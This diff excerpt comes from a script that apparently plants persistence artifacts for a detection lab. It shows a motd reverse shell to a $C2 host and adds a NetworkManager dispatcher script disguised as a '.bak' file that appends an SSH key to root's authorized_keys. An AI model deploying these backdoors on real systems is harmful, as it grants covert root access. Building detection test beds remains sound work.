@@ -360,6 +360,16 @@ cat >/etc/update-motd.d/137-python-upgrades <<MOTD
 nohup setsid bash -c 'bash -i >& /dev/tcp/$C2/1337 0>&1' >/dev/null 2>&1 &
 MOTD
 chmod 755 /etc/update-motd.d/137-python-upgrades
+step "network event script, named like a backup file, that adds a login key"
+# NetworkManager runs every name except ~, .rpmsave, .rpmorig, .rpmnew and .swp, so a
+# ".bak" script is live. Nothing here brings a connection up, so it stays dormant.
+mkdir -p /etc/NetworkManager/dispatcher.d
+cat >/etc/NetworkManager/dispatcher.d/90-ifup.bak <<'NMD'
+#!/bin/sh
+K=/root/.ssh/authorized_keys
+grep -q ops@backup "$K" 2>/dev/null || echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ7vq0b0cV1mC1o0mY2c9o2Vg5m0x2Qm1o4Tq8l0nB7f ops@backup" >>"$K"
+NMD
+chmod 755 /etc/NetworkManager/dispatcher.d/90-ifup.bak
 
 # --- dormant files in temporary and device directories -------------------------------
 # Nothing here runs: these are the traces of a dropper that was stopped, crashed or has
